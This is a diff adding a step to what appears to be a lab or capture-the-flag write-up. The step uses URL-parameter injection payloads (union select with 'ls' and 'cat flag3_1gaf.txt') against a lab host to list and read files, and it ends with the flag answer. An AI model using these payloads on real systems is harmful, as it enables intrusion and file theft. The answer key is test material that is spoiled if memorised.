@@ -14,3 +14,16 @@
 #The page displays the result of the id command (www-data)
 #Submit/verify the task on the platform
 ```
+
+## 10.3 p
+```bash
+#Open http://192.168.100.60/ in the browser
+#First, list files in the current directory using the URL parameter:
+# ?id=123 union select 'ls','ls','ls'-- x
+#Find flag3_1gaf.txt in the displayed list
+#Then read the flag using:
+# ?id=123 union select 'id','id','cat flag3_1gaf.txt'-- x
+#Copy the displayed flag and submit it on the platform
+```
+
+> **Answer:** `PJATK{CommandDB_848338d}`
